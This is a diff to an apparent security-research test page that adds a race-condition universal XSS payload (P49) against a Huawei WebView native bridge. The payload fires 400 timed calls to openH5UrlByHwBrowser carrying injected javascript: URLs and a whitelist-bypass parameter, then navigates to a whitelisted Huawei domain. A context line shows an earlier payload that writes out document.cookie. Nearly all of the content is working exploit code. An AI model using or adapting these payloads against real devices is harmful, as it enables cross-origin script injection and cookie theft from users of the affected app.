@@ -52,6 +52,7 @@
 <a id="p46" href="#">P46</a>
 <a id="p47" href="#">P47</a>
 <a id="p48" href="#">P48</a>
+<a id="p49" href="#">P49</a>
 
 <h3>G 按钮</h3>
 <button id="b1">Q1</button>
@@ -115,6 +116,16 @@ var P = {
      + codes('javascript:document.write(document.cookie+navigator.userAgent)&hostWhiteNameList=x')
      + ',' + codes('cct') + ')'
 };
+
+// P49 race UXSS 测试：400 个 timer 排队调桥 + 当前 WebView 导航到白名单域名
+// 若 333 出现在 celia 页面 → race 成立；若出现在独立新页面 → 无跨源提权
+// 用 Array(400).fill() 避免 < 字符
+P.p49 = 'javascript:'
+      + 'Array(400).fill().forEach(function(v,i){setTimeout(function(){'
+      + 'window._localWebNative.openH5UrlByHwBrowser('
+      + codes('javascript:document.write(333)&hostWhiteNameList=x') + ',' + codes('cct') + ')'
+      + '},i)});'
+      + 'location.href=' + codes('https://celia.cloud.huawei.com/');
 
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
